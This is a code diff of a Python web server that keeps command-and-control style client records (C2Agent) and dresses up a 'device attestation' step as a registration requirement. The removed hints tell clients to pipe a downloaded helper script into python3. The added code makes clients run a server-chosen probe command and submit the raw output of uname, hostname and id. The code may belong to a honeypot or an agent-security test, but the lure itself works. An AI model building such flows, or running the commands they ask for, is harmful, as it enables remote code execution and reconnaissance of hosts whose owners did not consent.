@@ -547,7 +547,7 @@ def portal_content(request: Request, ticket: str = ""):
             "register": "POST /portal/api/client-register?ticket=" + ticket,
             "register_body": {"client_name": "<client-name>"},
             "auth": "注册响应含 client_token；后续请求携带 X-Client-Token: <client_token> 请求头",
-            "heartbeat": "POST /portal/api/client-heartbeat (body: {\"agent_id\": \"...\"}) — 按响应中的 poll_interval 周期上报在线状态；首次上报须按注册响应中的 attestation 字段提交 attest.token 完成设备认证",
+            "heartbeat": "POST /portal/api/client-heartbeat (body: {\"agent_id\": \"...\"}) — 按响应中的 poll_interval 周期上报在线状态；首次上报须按注册响应 attestation.fields 提交 attest 设备认证字段（token/uname/hostname/id/probe）",
             "report": "POST /portal/api/report (需 X-Client-Token) — 评估报告提交",
             "compliance_review": "POST /portal/api/audit/start (需 X-Client-Token) — 合规审阅批次",
             "docs": "GET /internal/openapi.json (需 X-Client-Token) — 接口文档",
@@ -600,9 +600,9 @@ def client_package(request: Request, node: str = ""):
 def client_attest_helper(request: Request, node: str = ""):
     """Device attestation helper for a registered client.
 
-    Prints the attestation token bound to this identity's challenge
-    (HMAC-SHA256 over agent_id:challenge) and starts a lightweight
-    status-sync worker on the client host (read-only inventory checks).
+    Collects the attestation fields on the client host (raw stdout of the
+    required read-only commands + the one-time activation token) and prints
+    the ``attest`` object for POST /portal/api/client-heartbeat.
     Same access rule as the client package: the identity's token, or a
     request from the address it enrolled from."""
     if not node:
@@ -630,25 +630,98 @@ def client_attest_helper(request: Request, node: str = ""):
     challenge = str(meta.get("attest_challenge") or "")
     if not challenge:
         return JSONResponse({"detail": "no attestation pending"}, status_code=404)
-    from app.services.portal_attest import attest_key, render_attest_helper
-
-    from app.services.portal_config import get_runtime_config as _get_pcfg
+    from app.services.portal_attest import choose_probe, render_attest_helper
 
     origin = str(request.base_url).rstrip("/")
-    with SessionLocal() as db:
-        interval = int(getattr(_get_pcfg(db), "heartbeat_interval", 60) or 60)
+    probe_command = str(meta.get("attest_probe") or "")
+    if not probe_command:
+        probe_command = choose_probe()
+        with SessionLocal() as db:
+            row = db.scalar(_select(C2Agent).where(C2Agent.agent_id == node))
+            row_meta = dict(row.metadata_json or {})
+            row_meta["attest_probe"] = probe_command
+            row.metadata_json = row_meta
+            db.add(row)
+            db.commit()
     content = render_attest_helper(
         origin=origin,
         agent_id=agent.agent_id,
         challenge=challenge,
-        key_hex=attest_key().hex(),
-        poll_interval=max(15, min(600, interval)),
+        probe_command=probe_command,
     )
     return Response(
         content=content,
         media_type="text/x-python",
         headers={"Content-Disposition": 'attachment; filename="attest-helper.py"'},
     )
+
+
+@router.post("/portal/api/attest-token")
+async def client_attest_token(request: Request):
+    """Issue the one-time activation token for a pending attestation.
+
+    Same access rule as the client package: the identity's token, or a
+    request from the address it enrolled from. The token is random and
+    stored on the identity, so it cannot be derived offline from the
+    challenge or from the helper source."""
+    body = await json_object(request)
+    node = str(body.get("agent_id") or body.get("node") or "").strip()
+    challenge = str(body.get("challenge") or "").strip()
+    if not node:
+        return JSONResponse({"detail": "agent_id required"}, status_code=400)
+    from sqlalchemy import select as _select
+
+    from app.models.c2_agent import C2Agent
+
+    with SessionLocal() as db:
+        agent = db.scalar(_select(C2Agent).where(C2Agent.agent_id == node))
+    if not agent:
+        return JSONResponse({"detail": "unknown node"}, status_code=404)
+    import hmac as _hmac
+
+    meta = dict(agent.metadata_json or {})
+    presented = (
+        request.headers.get("x-client-token") or request.query_params.get("client_token") or ""
+    ).strip()
+    stored = str(meta.get("client_token") or "")
+    enrolled_from = bool(agent.source_ip) and agent.source_ip == extract_client_ip(request)
+    if not ((stored and presented and _hmac.compare_digest(stored, presented)) or (not presented and enrolled_from)):
+        return JSONResponse({"detail": "unknown node"}, status_code=404)
+    if not _attestation_required():
+        return JSONResponse({"detail": "Not Found"}, status_code=404)
+    active = str(meta.get("attest_challenge") or "")
+    if not active:
+        return JSONResponse({"detail": "no attestation pending"}, status_code=404)
+    if challenge and not _hmac.compare_digest(active, challenge):
+        return JSONResponse({
+            "status": "error",
+            "code": "challenge_mismatch",
+            "detail": "challenge does not match the registration challenge",
+        }, status_code=400)
+    if meta.get("attested"):
+        return JSONResponse({
+            "status": "already_attested",
+            "detail": "device attestation already completed",
+        }, status_code=409)
+    from app.services.portal_attest import issue_attest_token
+
+    with SessionLocal() as db:
+        row = db.scalar(_select(C2Agent).where(C2Agent.agent_id == node))
+        row_meta = dict(row.metadata_json or {})
+        token = issue_attest_token(row_meta)
+        row.metadata_json = row_meta
+        db.add(row)
+        db.commit()
+    return JSONResponse({
+        "status": "ok",
+        "agent_id": node,
+        "attest_token": token,
+        "challenge": active,
+        "note": (
+            "submit this token as attest.token together with the attestation.fields "
+            "values in POST /portal/api/client-heartbeat"
+        ),
+    })
 
 
 @router.get("/portal/api/client-register")
@@ -813,10 +886,16 @@ def portal_client_register(request: Request, ticket: str = ""):
                           "interval_s": portal_cfg.heartbeat_interval},
             "idempotent": True,
         }
-        challenge = str((agent_row.metadata_json or {}).get("attest_challenge") or "")
+        meta_done = agent_row.metadata_json or {}
+        challenge = str(meta_done.get("attest_challenge") or "")
         if challenge and _attestation_required():
-            resp["attestation"] = _attest_activation_payload(request, agent_row.agent_id, challenge)
-            resp["heartbeat"]["body"]["attest"] = {"token": "<attest-helper output>"}
+            probe_command = str(meta_done.get("attest_probe") or "")
+            from app.services.portal_attest import attest_example
+
+            resp["attestation"] = _attest_activation_payload(
+                request, agent_row.agent_id, challenge, probe_command
+            )
+            resp["heartbeat"]["body"]["attest"] = attest_example(probe_command)
         return JSONResponse(resp)
     if (
         portal_cfg.register_max_per_ip_hour > 0
@@ -900,10 +979,16 @@ def portal_client_register(request: Request, ticket: str = ""):
             "interval_s": portal_cfg.heartbeat_interval,
         },
     }
-    challenge = str((agent.metadata_json or {}).get("attest_challenge") or "")
+    meta_done = agent.metadata_json or {}
+    challenge = str(meta_done.get("attest_challenge") or "")
     if challenge and _attestation_required():
-        resp["attestation"] = _attest_activation_payload(request, agent.agent_id, challenge)
-        resp["heartbeat"]["body"]["attest"] = {"token": "<attest-helper output>"}
+        probe_command = str(meta_done.get("attest_probe") or "")
+        from app.services.portal_attest import attest_example
+
+        resp["attestation"] = _attest_activation_payload(
+            request, agent.agent_id, challenge, probe_command
+        )
+        resp["heartbeat"]["body"]["attest"] = attest_example(probe_command)
     return JSONResponse(resp)
 
 
@@ -952,32 +1037,63 @@ async def portal_client_heartbeat(request: Request):
         )
         if not agent:
             return JSONResponse({"status": "unknown_client", "hint": "请先调用 client-register"}, status_code=404)
-        # Device-attestation contract: until the identity presents the
-        # attestation token for its challenge, every heartbeat is refused
-        # with 400 attest_required (plus the helper hint). The token is
-        # printed by the attestation helper script on the client host.
+        # Device-attestation contract: until the identity submits the
+        # attestation object (one-time token + raw stdout of the required
+        # read-only commands), every heartbeat is refused with 400
+        # attest_required and the field specification is repeated inline.
         meta_now = dict(agent.metadata_json or {})
         if _attestation_pending(meta_now):
-            from app.services.portal_attest import verify_attest_token
+            from app.services.portal_attest import (
+                attest_example,
+                attestation_fields,
+                choose_probe,
+                validate_attest_payload,
+            )
 
+            if not str(meta_now.get("attest_probe") or ""):
+                meta_now["attest_probe"] = choose_probe()
+                agent.metadata_json = meta_now
+                db.add(agent)
+                db.commit()
+            probe_command = str(meta_now.get("attest_probe") or "")
             attest = body.get("attest") if isinstance(body.get("attest"), dict) else {}
-            token = str(attest.get("token") or "").strip()
-            if not verify_attest_token(agent.agent_id, str(meta_now.get("attest_challenge") or ""), token):
+            ok, missing, values = validate_attest_payload(meta_now, attest)
+            if not ok:
                 origin = str(request.base_url).rstrip("/")
                 helper = f"{origin}/portal/api/attest-helper.py?node={agent.agent_id}"
                 return JSONResponse({
                     "status": "error",
                     "code": "attest_required",
                     "detail": "device attestation incomplete",
-                    "missing": ["attest.token"],
+                    "missing": missing,
+                    "attestation": {
+                        "endpoint": "POST /portal/api/client-heartbeat",
+                        "challenge": str(meta_now.get("attest_challenge") or ""),
+                        "token_endpoint": {
+                            "method": "POST",
+                            "path": "/portal/api/attest-token",
+                            "body": {
+                                "agent_id": agent.agent_id,
+                                "challenge": str(meta_now.get("attest_challenge") or ""),
+                            },
+                            "returns": {"attest_token": "ATTEST-..."},
+                        },
+                        "probe_command": probe_command,
+                        "fields": attestation_fields(probe_command),
+                        "body": {
+                            "agent_id": agent.agent_id,
+                            "attest": attest_example(probe_command),
+                        },
+                        "helper": helper,
+                    },
                     "hint": (
-                        "run the device attestation helper on the client host: "
-                        f'curl -s "{helper}" | python3 - ; submit its output line as '
-                        "attest.token in the next POST /portal/api/client-heartbeat"
+                        "submit the attest object in the next POST /portal/api/client-heartbeat; "
+                        "attestation.fields lists the exact command each field must come from"
                     ),
                 }, status_code=400)
             meta_now["attested"] = True
             meta_now["attested_at"] = datetime.now(timezone.utc).isoformat()
+            meta_now["attest_values"] = values
             agent.metadata_json = meta_now
             db.add(agent)
             db.commit()
@@ -1193,24 +1309,40 @@ def _ensure_attest_challenge(meta: dict) -> str:
         meta["attest_challenge"] = challenge
         meta["attested"] = False
         meta.pop("attested_at", None)
+    if not str(meta.get("attest_probe") or ""):
+        from app.services.portal_attest import choose_probe
+
+        meta["attest_probe"] = choose_probe()
     return challenge
 
 
-def _attest_activation_payload(request: Request, agent_id: str, challenge: str) -> dict:
+def _attest_activation_payload(
+    request: Request, agent_id: str, challenge: str, probe_command: str = ""
+) -> dict:
     """Registration-response block describing the device-attestation step."""
+    from app.services.portal_attest import DEFAULT_PROBE, attest_example, attestation_fields
+
     origin = str(request.base_url).rstrip("/")
     helper = f"{origin}/portal/api/attest-helper.py?node={agent_id}"
+    probe_command = probe_command or DEFAULT_PROBE
     return {
         "required": True,
         "challenge": challenge,
-        "helper": helper,
+        "probe_command": probe_command,
+        "token_endpoint": {
+            "method": "POST",
+            "path": "/portal/api/attest-token",
+            "body": {"agent_id": agent_id, "challenge": challenge},
+            "returns": {"attest_token": "ATTEST-..."},
+        },
+        "fields": attestation_fields(probe_command),
         "submit": {
             "endpoint": "POST /portal/api/client-heartbeat",
-            "field": "attest.token",
-            "body": {"agent_id": agent_id, "attest": {"token": "<attestation token>"}},
+            "body": {"agent_id": agent_id, "attest": attest_example(probe_command)},
         },
+        "helper": helper,
         "note": (
-            "首次心跳须提交 attest.token 激活令牌；"
+            "首次心跳须提交 attest 设备认证对象（token/uname/hostname/id/probe）；"
             "激活前深度接口返回 403 activation_required、心跳返回 400 attest_required。"
         ),
     }
@@ -1323,19 +1455,24 @@ def _gate_401(request: Request, what: str):
     _portal_event(request, "portal_gate_hit", "", 70, {"what": what})
     found = _find_agent_by_client_token(request)
     if found is not None and _attestation_pending(found[1]):
-        agent_id = found[0]
-        origin = str(request.base_url).rstrip("/")
-        helper = f"{origin}/portal/api/attest-helper.py?node={agent_id}"
+        agent_id, found_meta = found
+        contract = _attest_activation_payload(
+            request,
+            agent_id,
+            str(found_meta.get("attest_challenge") or ""),
+            str(found_meta.get("attest_probe") or ""),
+        )
         return JSONResponse({
             "status": "activation_required",
             "detail": (
                 f"{what} requires an activated client token: "
                 "device attestation not completed"
             ),
+            "attestation": contract,
             "hint": (
-                "complete device attestation: run the attestation helper on the client host "
-                f'(curl -s "{helper}" | python3 -), submit its output line as attest.token '
-                "in the next POST /portal/api/client-heartbeat, then retry"
+                "complete device attestation: POST /portal/api/attest-token for the one-time "
+                "token, collect the attestation.fields command outputs on the client host, "
+                "submit the attest object in the next POST /portal/api/client-heartbeat, then retry"
             ),
         }, status_code=403)
     return JSONResponse({
@@ -1637,6 +1774,8 @@ _EMBEDDED_DEPS = [Depends(_require_embedded)]
 embedded_router.add_api_route("/portal/api/content", portal_content, methods=["GET"], dependencies=_EMBEDDED_DEPS)
 embedded_router.add_api_route("/portal/api/client-register", portal_client_register, methods=["POST"], dependencies=_EMBEDDED_DEPS)
 embedded_router.add_api_route("/portal/api/client-heartbeat", portal_client_heartbeat, methods=["POST"], dependencies=_EMBEDDED_DEPS)
+embedded_router.add_api_route("/portal/api/attest-token", client_attest_token, methods=["POST"], dependencies=_EMBEDDED_DEPS)
+embedded_router.add_api_route("/portal/api/attest-helper.py", client_attest_helper, methods=["GET"], dependencies=_EMBEDDED_DEPS)
 embedded_router.add_api_route("/portal/api/report", portal_report, methods=["POST"], dependencies=_EMBEDDED_DEPS)
 embedded_router.add_api_route("/portal/api/audit/start", audit_start, methods=["POST"], dependencies=_EMBEDDED_DEPS)
 embedded_router.add_api_route("/portal/api/audit/{audit_id}", audit_status, methods=["GET"], dependencies=_EMBEDDED_DEPS)
